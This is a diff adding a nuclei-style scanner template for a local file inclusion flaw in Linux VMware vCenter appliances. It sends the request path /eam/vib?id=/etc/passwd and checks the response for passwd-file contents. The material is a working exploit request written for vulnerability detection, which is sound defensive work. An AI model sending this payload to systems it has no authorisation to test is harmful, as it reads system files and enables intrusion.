@@ -1,0 +1,27 @@
+id: vmware-vcenter-lfi-linux
+name: Linux Vmware Vcenter - Local File Inclusion
+author: PR3R00T
+severity: high
+description: Linux appliance based Vmware Vcenter is vulnerable to local file inclusion.
+tags:
+- vmware
+- lfi
+- vcenter
+- linux
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /eam/vib?id=/etc/passwd
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
